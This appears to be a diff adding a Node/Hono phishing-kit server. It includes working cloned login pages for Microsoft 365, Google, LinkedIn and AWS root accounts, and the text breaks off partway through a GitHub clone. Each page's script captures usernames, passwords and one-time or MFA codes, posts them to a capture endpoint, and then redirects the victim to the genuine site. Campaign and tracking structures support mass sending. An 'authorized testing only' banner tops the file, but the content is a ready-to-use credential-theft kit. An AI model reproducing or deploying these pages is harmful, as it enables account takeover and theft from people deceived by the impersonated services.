@@ -1,0 +1,2002 @@
+     1→/**
+     2→ * ╔═══════════════════════════════════════════════════════════════════════════╗
+     3→ * ║                    CREDENTIAL HARVESTER & PHISHING KIT                     ║
+     4→ * ║                   EDUCATIONAL SECURITY TESTING TOOLKIT                      ║
+     5→ * ╚═══════════════════════════════════════════════════════════════════════════╝
+     6→ * 
+     7→ * ⚠️  WARNING: THIS TOOL IS FOR AUTHORIZED SECURITY TESTING ONLY!  ⚠️
+     8→ * 
+     9→ * This toolkit is designed exclusively for:
+    10→ * - Authorized penetration testing engagements
+    11→ * - Security awareness training programs
+    12→ * - Red team exercises with written permission
+    13→ * - Educational purposes in controlled environments
+    14→ * 
+    15→ * UNAUTHORIZED USE IS ILLEGAL AND UNETHICAL!
+    16→ */
+    17→
+    18→import { Hono } from 'hono';
+    19→import { serve } from '@hono/node-server';
+    20→import { v4 as uuidv4 } from 'uuid';
+    21→
+    22→const app = new Hono();
+    23→const PORT = 3068;
+    24→
+    25→// ============================================================================
+    26→// IN-MEMORY STORAGE (Educational Simulation)
+    27→// ============================================================================
+    28→
+    29→interface CapturedCredential {
+    30→  id: string;
+    31→  timestamp: string;
+    32→  templateId: string;
+    33→  campaignId?: string;
+    34→  username: string;
+    35→  password: string;
+    36→  otp?: string;
+    37→  ipAddress: string;
+    38→  userAgent: string;
+    39→  sessionToken?: string;
+    40→  screenshot?: string;
+    41→}
+    42→
+    43→interface Campaign {
+    44→  id: string;
+    45→  name: string;
+    46→  description: string;
+    47→  templateId: string;
+    48→  status: 'draft' | 'active' | 'completed' | 'paused';
+    49→  targets: string[];
+    50→  createdAt: string;
+    51→  launchedAt?: string;
+    52→  completedAt?: string;
+    53→  stats: {
+    54→    emailsSent: number;
+    55→    emailsOpened: number;
+    56→    linksClicked: number;
+    57→    credentialsSubmitted: number;
+    58→  };
+    59→}
+    60→
+    61→interface EmailTemplate {
+    62→  id: string;
+    63→  name: string;
+    64→  subject: string;
+    65→  body: string;
+    66→  category: 'phishing' | 'spear' | 'whaling' | 'smishing' | 'business';
+    67→}
+    68→
+    69→interface TrackingEvent {
+    70→  id: string;
+    71→  type: 'open' | 'click' | 'submit' | 'download';
+    72→  campaignId: string;
+    73→  targetEmail?: string;
+    74→  timestamp: string;
+    75→  ipAddress: string;
+    76→  userAgent: string;
+    77→  data?: Record<string, unknown>;
+    78→}
+    79→
+    80→// Storage
+    81→const capturedCredentials: CapturedCredential[] = [];
+    82→const campaigns: Campaign[] = [];
+    83→const trackingEvents: TrackingEvent[] = [];
+    84→
+    85→// ============================================================================
+    86→// PHISHING PAGE TEMPLATES
+    87→// ============================================================================
+    88→
+    89→const phishingTemplates = [
+    90→  {
+    91→    id: 'microsoft-365',
+    92→    name: 'Microsoft 365 Login',
+    93→    category: 'cloud',
+    94→    difficulty: 'advanced',
+    95→    description: 'Microsoft 365/Office 365 credential harvesting page',
+    96→    warning: 'High-fidelity clone - use only in authorized assessments',
+    97→    html: `<!DOCTYPE html>
+    98→<html lang="en">
+    99→<head>
+   100→    <meta charset="UTF-8">
+   101→    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   102→    <title>Sign in to your account</title>
+   103→    <style>
+   104→        * { margin: 0; padding: 0; box-sizing: border-box; }
+   105→        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #f3f2f1; }
+   106→        .container { max-width: 440px; margin: 80px auto; background: #fff; padding: 40px; box-shadow: 0 2px 6px rgba(0,0,0,0.1); }
+   107→        .logo { text-align: center; margin-bottom: 30px; }
+   108→        h1 { font-size: 24px; font-weight: 600; color: #1b1b1b; margin-bottom: 8px; }
+   109→        .subtitle { color: #605e5c; font-size: 15px; margin-bottom: 28px; }
+   110→        .input-group { margin-bottom: 16px; position: relative; }
+   111→        input[type="email"], input[type="password"], input[type="text"] { width: 100%; padding: 8px 12px; border: 1px solid #8a8886; border-radius: 2px; font-size: 15px; outline: none; }
+   112→        input:focus { border-color: #0067b8; }
+   113→        button { width: 100%; padding: 10px; background: #0067b8; color: white; border: none; border-radius: 2px; font-size: 15px; cursor: pointer; margin-top: 16px; }
+   114→        button:hover { background: #005da6; }
+   115→        .options { display: flex; justify-content: space-between; margin-top: 20px; font-size: 13px; }
+   116→        a { color: #0067b8; text-decoration: none; }
+   117→        a:hover { text-decoration: underline; }
+   118→        .error { color: #a80000; font-size: 13px; margin-top: 8px; display: none; }
+   119→        .otp-section { display: none; margin-top: 20px; }
+   120→        .back-btn { background: transparent; color: #0067b8; padding: 0; margin-top: 8px; text-align: left; }
+   121→    </style>
+   122→</head>
+   123→<body>
+   124→    <div class="container">
+   125→        <div class="logo">
+   126→            <svg height="30" viewBox="0 0 108 23" fill="none" xmlns="http://www.w3.org/2000/svg">
+   127→                <path d="M11.079 0C4.959 0 0 4.959 0 11.079s4.959 11.079 11.079 11.079 11.079-4.959 11.079-11.079S17.199 0 11.079 0z" fill="#f25022"/>
+   128→                <path d="M25.842 0c-6.12 0-11.079 4.959-11.079 11.079s4.959 11.079 11.079 11.079 11.079-4.959 11.079-11.079S31.962 0 25.842 0z" fill="#7fba00"/>
+   129→                <path d="M11.079 14.821c-6.12 0-11.079 4.959-11.079 11.079S4.959 36.979 11.079 36.979s11.079-4.959 11.079-11.079-4.959-11.079-11.079-11.079z" fill="#00a4ef"/>
+   130→                <path d="M25.842 14.821c-6.12 0-11.079 4.959-11.079 11.079s4.959 11.079 11.079 11.079 11.079-4.959 11.079-11.079-4.959-11.079-11.079-11.079z" fill:#ffb900"/>
+   131→            </svg>
+   132→        </div>
+   133→        <h1>Sign in</h1>
+   134→        <p class="subtitle">to continue to Microsoft 365</p>
+   135→        
+   136→        <form id="loginForm">
+   137→            <div class="input-group">
+   138→                <input type="email" name="username" placeholder="Email, phone, or Skype" required autocomplete="off">
+   139→            </div>
+   140→            <div class="input-group">
+   141→                <input type="password" name="password" placeholder="Password" required>
+   142→            </div>
+   143→            <div class="error" id="errorMsg">Your password is incorrect</div>
+   144→            <button type="submit" id="nextBtn">Next</button>
+   145→            
+   146→            <div class="otp-section" id="otpSection">
+   147→                <p style="font-size:14px;color:#605e5c;margin-bottom:12px;">Enter the code from your authenticator app</p>
+   148→                <div class="input-group">
+   149→                    <input type="text" name="otp" placeholder="Enter code" maxlength="6" pattern="[0-9]{6}">
+   150→                </div>
+   151→                <button type="button" id="verifyBtn">Verify</button>
+   152→                <button type="button" class="back-btn" id="backBtn">← Back</button>
+   153→            </div>
+   154→        </form>
+   155→        
+   156→        <div class="options">
+   157→            <a href="#">Can't access your account?</a>
+   158→            <a href="#">Create one!</a>
+   159→        </div>
+   160→    </div>
+   161→
+   162→    <!-- EDUCATIONAL: Credential Capture Script -->
+   163→    <script>
+   164→        const form = document.getElementById('loginForm');
+   165→        const nextBtn = document.getElementById('nextBtn');
+   166→        const otpSection = document.getElementById('otpSection');
+   167→        
+   168→        function captureCredentials(data) {
+   169→            fetch('/api/capture', {
+   170→                method: 'POST',
+   171→                headers: { 'Content-Type': 'application/json' },
+   172→                body: JSON.stringify({
+   173→                    ...data,
+   174→                    templateId: 'microsoft-365',
+   175→                    timestamp: new Date().toISOString(),
+   176→                    userAgent: navigator.userAgent,
+   177→                })
+   178→            });
+   179→        }
+   180→        
+   181→        form.addEventListener('submit', async (e) => {
+   182→            e.preventDefault();
+   183→            const formData = new FormData(form);
+   184→            const username = formData.get('username');
+   185→            const password = formData.get('password');
+   186→            
+   187→            captureCredentials({ username, password });
+   188→            
+   189→            if (!otpSection.style.display || otpSection.style.display === 'none') {
+   190→                otpSection.style.display = 'block';
+   191→                document.querySelector('.input-group:nth-child(2)').style.display = 'none';
+   192→                nextBtn.style.display = 'none';
+   193→            }
+   194→        });
+   195→
+   196→        document.getElementById('verifyBtn').addEventListener('click', () => {
+   197→            const otp = document.querySelector('[name="otp"]').value;
+   198→            if (otp && otp.length === 6) {
+   199→                captureCredentials({ otp });
+   200→                window.location.href = 'https://www.microsoft.com';
+   201→            }
+   202→        });
+   203→    </script>
+   204→</body>
+   205→</html>`
+   206→  },
+   207→  {
+   208→    id: 'google-login',
+   209→    name: 'Google Account Login',
+   210→    category: 'oauth',
+   211→    difficulty: 'advanced',
+   212→    description: 'Google OAuth phishing page with credential capture',
+   213→    warning: 'OAuth deception page - authorized testing only',
+   214→    html: `<!DOCTYPE html>
+   215→<html lang="en">
+   216→<head>
+   217→    <meta charset="UTF-8">
+   218→    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   219→    <title>Sign in - Google Accounts</title>
+   220→    <style>
+   221→        * { margin: 0; padding: 0; box-sizing: border-box; }
+   222→        body { font-family: 'Roboto', arial, sans-serif; background: #fff; min-height: 100vh; display: flex; align-items: center; justify-content: center; }
+   223→        .container { width: 450px; padding: 48px 40px 36px; }
+   224→        .logo { text-align: center; margin-bottom: 32px; }
+   225→        h1 { font-size: 24px; font-weight: 400; color: #202124; margin-bottom: 16px; }
+   226→        .subtitle { font-size: 16px; color: #202124; line-height: 1.5; margin-bottom: 26px; }
+   227→        .input-container { position: relative; margin-bottom: 24px; }
+   228→        input { width: 100%; padding: 13px 15px; border: 1px solid #dadce0; border-radius: 4px; font-size: 16px; outline: none; transition: border-color 0.2s; }
+   229→        input:focus { border-color: #1a73e8; }
+   230→        button { width: 100%; padding: 10px 0; background: #1a73e8; color: white; border: none; border-radius: 4px; font-size: 14px; font-weight: 500; cursor: pointer; letter-spacing: 0.25px; }
+   231→        button:hover { background: #1765cc; }
+   232→        .forgot { text-align: right; margin-top: 18px; }
+   233→        .forgot a { color: #1a73e8; font-size: 14px; text-decoration: none; }
+   234→        .create-account { text-align: center; margin-top: 32px; padding-top: 24px; border-top: 1px solid #dadce0; }
+   235→        .create-account a { color: #1a73e8; font-size: 14px; font-weight: 500; text-decoration: none; }
+   236→        .language { text-align: center; margin-top: 40px; font-size: 12px; color: #5f6368; }
+   237→        .otp-box { display: none; margin-top: 20px; padding-top: 20px; border-top: 1px solid #dadce0; }
+   238→    </style>
+   239→</head>
+   240→<body>
+   241→    <div class="container">
+   242→        <div class="logo">
+   243→            <svg width="75" height="24" viewBox="0 0 75 24"><title>Google</title><path d="M67.954 16.76c-.07-.584-.123-1.297-.155-2.138l-.031-1.39h-.062c-.217.93-.493 1.786-.83 2.567L64.08 21.92h-1.88l-2.854-6.69c-.337-.782-.613-1.637-.83-2.567h-.062l-.03 1.39c-.033.84-.086 1.554-.156 2.137l-.462 5.24H55.96l1.27-10.99h2.68l2.72 6.45c.216.51.43 1.09.644 1.74.214.65.37 1.19.47 1.62h.062c.1-.43.256-.97.47-1.62.214-.65.428-1.23.644-1.74l2.72-6.45h2.68l1.27 10.99h-2.35l-.462-5.24zM50.02 22c-1.61 0-2.89-.52-3.84-1.56-.95-1.04-1.42-2.42-1.42-4.14 0-1.82.5-3.28 1.5-4.38 1-1.1 2.34-1.65 4.01-1.65.77 0 1.47.1 2.1.3.63.2 1.14.47 1.53.81l-.86 1.71c-.38-.28-.81-.5-1.29-.66-.48-.16-.98-.24-1.5-.24-1.04 0-1.87.36-2.48 1.08-.61.72-.91 1.71-.91 2.97 0 1.18.28 2.11.84 2.79.56.68 1.34 1.02 2.34 1.02.54 0 1.05-.08 1.53-.24.48-.16.92-.41 1.32-.74l.82 1.7c-.45.38-1 .68-1.66.9-.66.22-1.36.33-2.09.33zm-12.53-.77c-.57.59-1.28.88-2.13.88-.85 0-1.56-.29-2.13-.88-.57-.59-.85-1.36-.85-2.31V10.5h2.3v7.94c0 .44.11.79.33 1.04.22.25.5.38.84.38.34 0 .62-.13.84-.38.22-.25.33-.6.33-1.04V10.5h2.3v8.42c0 .95-.28 1.72-.85 2.31zM28.5 22c-1.54 0-2.77-.5-3.68-1.5-.91-1-1.37-2.34-1.37-4.02 0-1.76.48-3.18 1.44-4.26.96-1.08 2.24-1.62 3.84-1.62.72 0 1.38.1 1.98.29.6.19 1.1.46 1.5.8l-.84 1.72c-.36-.26-.76-.46-1.2-.6-.44-.14-.9-.21-1.38-.21-.96 0-1.72.33-2.28.99-.56.66-.84 1.58-.84 2.76 0 1.12.26 2 .78 2.64.52.64 1.24.96 2.16.96.5 0 .97-.08 1.41-.24.44-.16.84-.4 1.2-.72l.84 1.68c-.42.36-.94.64-1.56.84-.62.2-1.27.29-1.96.29zm-10.1-11.5h2.3v10.99h-2.3V10.5zm1.15-1.2c-.44 0-.8-.14-1.08-.42-.28-.28-.42-.63-.42-1.05 0-.42.14-.77.42-1.05.28-.28.64-.42 1.08-.42.44 0 .8.14 1.08.42.28.28.42.63.42 1.05 0 .42-.14.77-.42 1.05-.28.28-.64.42-1.08.42zM4.68 21.5l-3.72-11h2.46l1.92 6.24c.24.78.44 1.5.6 2.16h.06c.16-.66.36-1.38.6-2.16l1.92-6.24h2.4l-3.72 11H4.68z" fill="#5F6368"/><path d="M27.68 12.22c-.7-.7-1.54-1.05-2.52-1.05-.98 0-1.82.35-2.52 1.05-.7.7-1.05 1.55-1.05 2.55 0 1 .35 1.85 1.05 2.55.7.7 1.54 1.05 2.52 1.05.98 0 1.82-.35 2.52-1.05.7-.7 1.05-1.55 1.05-2.55 0-1-.35-1.85-1.05-2.55z" fill="#4285F4"/><path d="M18.54 10.17c-.7.7-1.05 1.55-1.05 2.55v8.78h-3.66v-8.78c0-1.88.67-3.49 2.01-4.83 1.34-1.34 2.95-2.01 4.83-2.01 1.88 0 3.49.67 4.83 2.01 1.34 1.34 2.01 2.95 2.01 4.83 0 1.88-.67 3.49-2.01 4.83-1.34 1.34-2.95 2.01-4.83 2.01-1.88 0-3.49-.67-4.83-2.01l2.59-2.59c.7.7 1.54 1.05 2.52 1.05.98 0 1.82-.35 2.52-1.05.7-.7 1.05-1.55 1.05-2.55 0-1-.35-1.85-1.05-2.55-.7-.7-1.54-1.05-2.52-1.05-.98 0-1.82.35-2.52 1.05l-2.59-2.59z" fill="#EA4335"/><path d="M12.51 10.17c-1.34 1.34-2.01 2.95-2.01 4.83 0 1.88.67 3.49 2.01 4.83l-2.59 2.59c-1.34-1.34-2.01-2.95-2.01-4.83 0-1.88.67-3.49 2.01-4.83l2.59 2.59z" fill="#FBBC05"/><path d="M12.51 6.34c1.34-1.34 2.95-2.01 4.83-2.01 1.88 0 3.49.67 4.83 2.01L19.58 8.93c-.7-.7-1.54-1.05-2.52-1.05-.98 0-1.82.35-2.52 1.05L12.51 6.34z" fill="#34A853"/></svg>
+   244→        </div>
+   245→        <h1>Sign in</h1>
+   246→        <p class="subtitle">Use your Google Account</p>
+   247→        
+   248→        <form id="gLoginForm">
+   249→            <div class="input-container">
+   250→                <input type="email" name="email" placeholder=" " required autocomplete="off">
+   251→                <label>Email or phone</label>
+   252→            </div>
+   253→            <div class="input-container">
+   254→                <input type="password" name="password" placeholder=" " required>
+   255→                <label>Password</label>
+   256→            </div>
+   257→            <div class="forgot">
+   258→                <a href="#">Forgot email?</a>
+   259→            </div>
+   260→            <button type="submit">Next</button>
+   261→            
+   262→            <div class="otp-box" id="otpBox">
+   263→                <div class="otp-title">2-Step Verification</div>
+   264→                <div class="phone-display" id="phoneDisplay">••• ••• ••23</div>
+   265→                <div class="input-container">
+   266→                    <input type="text" name="otp" placeholder=" " maxlength="6">
+   267→                    <label>Enter your code</label>
+   268→                </div>
+   269→                <button type="button" id="otpNext">Next</button>
+   270→            </div>
+   271→        </form>
+   272→        
+   273→        <div class="create-account">
+   274→            <a href="#">Create account</a>
+   275→        </div>
+   276→    </div>
+   277→
+   278→    <script>
+   279→        const form = document.getElementById('gLoginForm');
+   280→        const otpBox = document.getElementById('otpBox');
+   281→        
+   282→        form.addEventListener('submit', async (e) => {
+   283→            e.preventDefault();
+   284→            const fd = new FormData(form);
+   285→            
+   286→            await fetch('/api/capture', {
+   287→                method: 'POST',
+   288→                headers: { 'Content-Type': 'application/json' },
+   289→                body: JSON.stringify({
+   290→                    username: fd.get('email'),
+   291→                    password: fd.get('password'),
+   292→                    templateId: 'google-login',
+   293→                    timestamp: new Date().toISOString(),
+   294→                    userAgent: navigator.userAgent
+   295→                })
+   296→            });
+   297→            
+   298→            otpBox.style.display = 'block';
+   299→            e.target.querySelector('button[type="submit"]').style.display = 'none';
+   300→        });
+   301→
+   302→        document.getElementById('otpNext').addEventListener('click', async () => {
+   303→            const otp = document.querySelector('[name="otp"]').value;
+   304→            await fetch('/api/capture', {
+   305→                method: 'POST',
+   306→                headers: { 'Content-Type': 'application/json' },
+   307→                body: JSON.stringify({ otp, templateId: 'google-login', timestamp: new Date().toISOString() })
+   308→            });
+   309→            window.location.href = 'https://myaccount.google.com';
+   310→        });
+   311→    </script>
+   312→</body>
+   313→</html>`
+   314→  },
+   315→  {
+   316→    id: 'linkedin-login',
+   317→    name: 'LinkedIn Login',
+   318→    category: 'social',
+   319→    difficulty: 'intermediate',
+   320→    description: 'LinkedIn professional network credential harvest',
+   321→    warning: 'Social engineering vector - authorized use only',
+   322→    html: `<!DOCTYPE html>
+   323→<html lang="en">
+   324→<head>
+   325→    <meta charset="UTF-8">
+   326→    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   327→    <title>LinkedIn Login, Sign in | LinkedIn</title>
+   328→    <style>
+   329→        * { margin: 0; padding: 0; box-sizing: border-box; }
+   330→        body { font-family: -apple-system, system-ui, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; background: #f3f2ef; min-height: 100vh; }
+   331→        .header { background: #283e4a; height: 52px; display: flex; align-items: center; padding: 0 16px; }
+   332→        .gh-logo { height: 32px; fill: #fff; }
+   333→        .main { max-width: 400px; margin: 40px auto; background: #fff; border-radius: 4px; box-shadow: 0 0 0 1px rgba(0,0,0,.15), 0 2px 4px rgba(0,0,0,.2); overflow: hidden; }
+   334→        .card-header { padding: 24px; text-align: center; border-bottom: 1px solid #dddfe2; }
+   335→        .card-header h1 { font-size: 22px; color: #000; font-weight: 400; }
+   336→        .card-body { padding: 24px; }
+   337→        .input-group { margin-bottom: 16px; }
+   338→        input { width: 100%; padding: 10px 12px; border: 1px solid #dddfe2; border-radius: 4px; font-size: 16px; outline: none; }
+   339→        input:focus { border-color: #0073b1; box-shadow: 0 0 0 1px #0073b1; }
+   340→        button { width: 100%; padding: 10px; background: #0073b1; color: white; border: none; border-radius: 24px; font-size: 16px; font-weight: 600; cursor: pointer; }
+   341→        button:hover { background: #006097; }
+   342→        .divider { text-align: center; margin: 20px 0; color: #666; position: relative; }
+   343→        .divider::before, .divider::after { content: ''; position: absolute; top: 50%; width: 40%; height: 1px; background: #dddfe2; }
+   344→        .divider::before { left: 0; }
+   345→        .divider::after { right: 0; }
+   346→        .oauth-btn { width: 100%; padding: 8px; background: #fff; border: 1px solid #dddfe2; border-radius: 24px; font-size: 14px; cursor: pointer; margin-bottom: 10px; display: flex; align-items: center; justify-content: center; gap: 8px; }
+   347→        .footer-links { text-align: center; margin-top: 20px; font-size: 13px; }
+   348→        .footer-links a { color: #0073b1; text-decoration: none; margin: 0 8px; }
+   349→        .join-text { text-align: center; margin-top: 20px; font-size: 14px; color: #666; }
+   350→        .join-text a { color: #0073b1; font-weight: 600; text-decoration: none; }
+   351→    </style>
+   352→</head>
+   353→<body>
+   354→    <header class="header">
+   355→        <svg class="gh-logo" viewBox="0 0 135 34"><title>LinkedIn</title><path d="M23.63 32.85H17.5V12.4h6.13v20.45zM20.56 9.75a3.55 3.55 0 113.55-3.55 3.55 3.55 0 01-3.55 3.55m30.6 23.1h-6.12V22.9c0-2.28-.04-5.22-3.18-5.22-3.18 0-3.67 2.48-3.67 5.04v9.13h-6.12V12.4h5.88v2.8h.08a6.44 6.44 0 015.8-3.18c6.2 0 7.34 4.08 7.34 9.38v11.45zM9.68 9.68A3.55 3.55 0 106.13 6.13a3.55 3.55 0 003.55 3.55M14.34 32.85H5V12.4h9.34v20.45zM117.39 0H4.23A4.07 4.07 0 00.17 4.01v25.98A4.07 4.07 0 004.23 34h113.16a4.08 4.08 0 004.06-4.01V4.01A4.08 4.08 0 00117.39 0" fill="#0073b1"/></svg>
+   356→    </header>
+   357→    
+   358→    <main class="main">
+   359→        <div class="card-header">
+   360→            <h1>Sign in</h1>
+   361→            <p style="color:#666;font-size:14px;margin-top:8px;">Stay updated on your professional world</p>
+   362→        </div>
+   363→        
+   364→        <div class="card-body">
+   365→            <form id="liForm">
+   366→                <div class="input-group">
+   367→                    <input type="email" name="email" placeholder="Email" required>
+   368→                </div>
+   369→                <div class="input-group">
+   370→                    <input type="password" name="password" placeholder="Password" required>
+   371→                </div>
+   372→                <button type="submit">Sign in</button>
+   373→                
+   374→                <div class="footer-links">
+   375→                    <a href="#">Forgot password?</a>
+   376→                </div>
+   377→            </form>
+   378→            
+   379→            <div class="divider">or</div>
+   380→            
+   381→            <button class="oauth-btn">
+   382→                <svg width="18" height="18" viewBox="0 0 18 18"><path fill="#4285F4" d="M17.64 9.2c0-.637-.057-1.251-.164-1.84H9v3.481h4.844c-.209 1.125-.843 2.078-1.796 2.717v2.258h2.908c1.702-1.567 2.684-3.874 2.684-6.615z"/><path fill="#34A853" d="M9 18c2.43 0 4.467-.806 5.956-2.184l-2.908-2.258c-.806.54-1.837.86-3.048.86-2.344 0-4.328-1.584-5.036-3.711H.957v2.332A8.997 8.997 0 009 18z"/><path fill="#FBBC05" d="M3.964 10.707c-.18-.54-.282-1.117-.282-1.707 0-.59.102-1.167.282-1.707V4.961H.957A8.996 8.996 0 000 9c0 1.452.348 2.827.957 4.039l3.007-2.332z"/><path fill="#EA4335" d="M9 3.58c1.321 0 2.508.454 3.44 1.345l2.582-2.58C13.463.891 11.426 0 9 0A8.997 8.997 0 00.957 4.96L3.964 7.29C4.672 5.163 6.656 3.58 9 3.58z"/></svg>
+   383→                Sign in with Google
+   384→            </button>
+   385→            
+   386→            <div class="join-text">
+   387→                New to LinkedIn? <a href="#">Join now</a>
+   388→            </div>
+   389→        </div>
+   390→    </main>
+   391→
+   392→    <script>
+   393→        document.getElementById('liForm').addEventListener('submit', async (e) => {
+   394→            e.preventDefault();
+   395→            const fd = new FormData(e.target);
+   396→            await fetch('/api/capture', {
+   397→                method: 'POST',
+   398→                headers: { 'Content-Type': 'application/json' },
+   399→                body: JSON.stringify({
+   400→                    username: fd.get('email'),
+   401→                    password: fd.get('password'),
+   402→                    templateId: 'linkedin-login',
+   403→                    timestamp: new Date().toISOString(),
+   404→                    userAgent: navigator.userAgent
+   405→                })
+   406→            });
+   407→            window.location.href = 'https://www.linkedin.com/feed/';
+   408→        });
+   409→    </script>
+   410→</body>
+   411→</html>`
+   412→  },
+   413→  {
+   414→    id: 'aws-console',
+   415→    name: 'AWS Console Login',
+   416→    category: 'cloud',
+   417→    difficulty: 'advanced',
+   418→    description: 'Amazon Web Services console credential harvest',
+   419→    warning: 'Cloud credential theft - extreme caution required',
+   420→    html: `<!DOCTYPE html>
+   421→<html lang="en">
+   422→<head>
+   423→    <meta charset="UTF-8">
+   424→    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   425→    <title>AWS Management Console</title>
+   426→    <style>
+   427→        * { margin: 0; padding: 0; box-sizing: border-box; }
+   428→        body { font-family: 'Amazon Ember', 'Helvetica Neue', Helvetica, Arial, sans-serif; background: #fff; }
+   429→        .navbar { background: #232f3e; height: 40px; display: flex; align-items: center; padding: 0 20px; }
+   430→        .aws-logo { height: 20px; fill: #d93434; }
+   431→        .nav-text { color: #fff; font-size: 13px; margin-left: 20px; }
+   432→        .container { max-width: 380px; margin: 60px auto; padding: 20px; }
+   433→        .card { background: #fff; border: 1px solid #d5dbdb; border-radius: 4px; padding: 32px; box-shadow: 0 2px 4px rgba(0,0,0,.05); }
+   434→        h1 { font-size: 24px; color: #16191f; font-weight: 300; margin-bottom: 8px; }
+   435→        .subtitle { font-size: 14px; color: #545b64; margin-bottom: 24px; }
+   436→        .root-input { margin-bottom: 16px; }
+   437→        label { display: block; font-size: 13px; color: #16191f; font-weight: 700; margin-bottom: 6px; }
+   438→        input { width: 100%; padding: 8px 10px; border: 1px solid #aab7b8; border-radius: 3px; font-size: 14px; outline: none; }
+   439→        input:focus { border-color: #0078d4; box-shadow: 0 0 0 3px rgba(0,115,187,.15); }
+   440→        .help-link { font-size: 12px; color: #0078d4; text-decoration: none; float: right; margin-top: 4px; }
+   441→        button { width: 100%; padding: 10px; background: #ec711; color: #fff; border: none; border-radius: 3px; font-size: 14px; font-weight: 700; cursor: pointer; margin-top: 16px; }
+   442→        button:hover { background: #eb5f07; }
+   443→        .account-help { text-align: center; margin-top: 24px; font-size: 13px; }
+   444→        .account-help a { color: #0078d4; text-decoration: none; }
+   445→        .mfa-section { display: none; margin-top: 20px; padding-top: 20px; border-top: 1px solid #d5dbdb; }
+   446→        .device-name { font-size: 13px; color: #545b64; margin-bottom: 12px; }
+   447→    </style>
+   448→</head>
+   449→<body>
+   450→    <nav class="navbar">
+   451→        <svg class="aws-logo" viewBox="0 0 60 30"><path d="M37.7 19.5c-.9.5-1.9.8-3 .8-2.5 0-4.5-1.5-5.3-3.6h12.3c.1-.5.1-1 .1-1.5 0-4.4-3.6-8-8-8s-8 3.6-8 8 3.6 8 8 8c2.2 0 4.2-.9 5.6-2.3l-1.7-1.4zM33.8 10c1.9 0 3.5 1.2 4.1 2.9h-8.2c.6-1.7 2.2-2.9 4.1-2.9zM11.4 19.5c-.9.5-1.9.8-3 .8-2.5 0-4.5-1.5-5.3-3.6h12.3c.1-.5.1-1 .1-1.5 0-4.4-3.6-8-8-8s-8 3.6-8 8 3.6 8 8 8c2.2 0 4.2-.9 5.6-2.3l-1.7-1.4zM7.5 10c1.9 0 3.5 1.2 4.1 2.9H3.4c.6-1.7 2.2-2.9 4.1-2.9zM20.8 8h2.5v2.2h-2.5V8zM20.8 11.5h2.5V20h-2.5v-8.5zM25.5 11.5h2.4v1.2c.6-.9 1.7-1.4 2.8-1.4 2.4 0 4 1.8 4 4.3V20h-2.5v-4.1c0-1.4-.9-2.3-2.1-2.3-1.3 0-2.2.9-2.2 2.3V20h-2.4v-8.5zM48.6 8h4.5c2.8 0 4.8 2 4.8 4.7s-2 4.7-4.8 4.7h-2v2.6h-2.5V8zm2.5 2.2v5h2c1.4 0 2.3-1.1 2.3-2.5s-.9-2.5-2.3-2.5h-2z"/></svg>
+   452→        <span class="nav-text">aws</span>
+   453→    </nav>
+   454→    
+   455→    <div class="container">
+   456→        <div class="card">
+   457→            <h1>Sign in</h1>
+   458→            <p class="subtitle">to your AWS account</p>
+   459→            
+   460→            <form id="awsForm">
+   461→                <div class="root-input">
+   462→                    <label>Root user email address</label>
+   463→                    <input type="email" name="email" required>
+   464→                    <a href="#" class="help-link">Need help?</a>
+   465→                </div>
+   466→                
+   467→                <div class="root-input">
+   468→                    <label>Password</label>
+   469→                    <input type="password" name="password" required>
+   470→                    <a href="#" class="help-link">Forgot password?</a>
+   471→                </div>
+   472→                
+   473→                <button type="submit">Sign in to the root account</button>
+   474→                
+   475→                <div class="mfa-section" id="mfaSection">
+   476→                    <div class="device-name">MFA device: arn:aws:iam::123456789:mfa/root-account-mfa-device</div>
+   477→                    <div class="root-input">
+   478→                        <label>MFA code</label>
+   479→                        <input type="text" name="mfa" maxlength="6" pattern="[0-9]{6}">
+   480→                    </div>
+   481→                    <button type="button" id="mfaSubmit">Verify MFA</button>
+   482→                </div>
+   483→            </form>
+   484→            
+   485→            <div class="account-help">
+   486→                <a href="#">Create a new AWS account</a>
+   487→            </div>
+   488→        </div>
+   489→    </div>
+   490→
+   491→    <script>
+   492→        document.getElementById('awsForm').addEventListener('submit', async (e) => {
+   493→            e.preventDefault();
+   494→            const fd = new FormData(e.target);
+   495→            await fetch('/api/capture', {
+   496→                method: 'POST',
+   497→                headers: { 'Content-Type': 'application/json' },
+   498→                body: JSON.stringify({
+   499→                    username: fd.get('email'),
+   500→                    password: fd.get('password'),
+   501→                    templateId: 'aws-console',
+   502→                    timestamp: new Date().toISOString(),
+   503→                    userAgent: navigator.userAgent
+   504→                })
+   505→            });
+   506→            document.getElementById('mfaSection').style.display = 'block';
+   507→            e.target.querySelector('button[type="submit"]').style.display = 'none';
+   508→        });
+   509→
+   510→        document.getElementById('mfaSubmit').addEventListener('click', async () => {
+   511→            const mfa = document.querySelector('[name="mfa"]').value;
+   512→            await fetch('/api/capture', {
+   513→                method: 'POST',
+   514→                headers: { 'Content-Type': 'application/json' },
+   515→                body: JSON.stringify({ otp: mfa, templateId: 'aws-console', timestamp: new Date().toISOString() })
+   516→            });
+   517→            window.location.href = 'https://console.aws.amazon.com/console/home';
+   518→        });
+   519→    </script>
+   520→</body>
+   521→</html>`
+   522→  },
+   523→  {
+   524→    id: 'github-login',
+   525→    name: 'GitHub Login',
+   526→    category: 'developer',
+   527→    difficulty: 'intermediate',
+   528→    description: 'GitHub developer credential harvest',
+   529→    warning: 'Developer credential theft - authorized testing only',
+   530→    html: `<!DOCTYPE html>
+   531→<html lang="en">
+   532→<head>
+   533→    <meta charset="UTF-8">
+   534→    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   535→    <title>Sign in to GitHub · GitHub</title>
+   536→    <style>
+   537→        * { margin: 0; padding: 0; box-sizing: border-box; }
+   538→        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Helvetica, Arial, sans-serif; background: #fff; color: #24292f; }
+   539→        .header { background: #24292f; padding: 16px 32px; display: flex; align-items: center; }
+   540→        .gh-logo { fill: #fff; height: 32px; }
+   541→        .container { max-width: 340px; margin: 60px auto; padding: 0 20px; }
+   542→        h1 { font-size: 24px; font-weight: 300; margin-bottom: 16px; }
+   543→        p { font-size: 14px; color: #57606a; margin-bottom: 20px; line-height: 1.5; }
+   544→        .form-control { margin-bottom: 16px; }
